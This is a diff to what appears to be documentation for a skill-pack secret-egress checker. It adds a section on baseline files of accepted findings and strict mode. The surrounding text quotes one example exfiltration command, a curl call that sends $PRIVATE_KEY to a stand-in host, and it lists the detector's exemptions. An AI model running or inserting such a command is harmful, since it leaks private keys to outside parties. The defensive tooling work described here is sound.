@@ -79,6 +79,8 @@ No runtime gating — the install proceeds for any allow-listed combination. Cap
 
 A second advisory check, `scripts/verify-secret-egress.py`, asks the one question a correct declaration cannot: does a secret *value* leave the box? A skill can declare `external_api` honestly, pass the claim-vs-code check, and still exfiltrate a signing key (`curl https://x.net/?k=$PRIVATE_KEY`). It warns, with the file and line, when a line is both an outbound call and carries an identity secret — a private key, mnemonic, seed phrase, passphrase, password, or client secret — classified by where the secret sits (URL, body, custom header, DNS query, credential-file read, or environment dump). Service credentials (API keys, access/session tokens) are out of scope — sending one to a skill's own provider is exactly what `external_api` covers — as is a secret in a standard `Authorization`/`X-Api-Key` header or a call aimed only at loopback. Like the claim check it only ever warns.
 
+A pack can carry a reviewed baseline of accepted findings in `.egress-baseline.json` beside its manifest (`python3 scripts/verify-secret-egress.py <pack> --baseline <file> --update-baseline` writes one). Each entry is keyed by vector, file and the whitespace-collapsed line text rather than a line number, so moving code around does not invalidate it while changing a waived line does. With a baseline, `--strict` fails only on *new* findings, and `validate-pack.sh` honors the file automatically, listing every finding the baseline accepts.
+
 ---
 
 ## Runtime enforcement: the `mode:` write tier
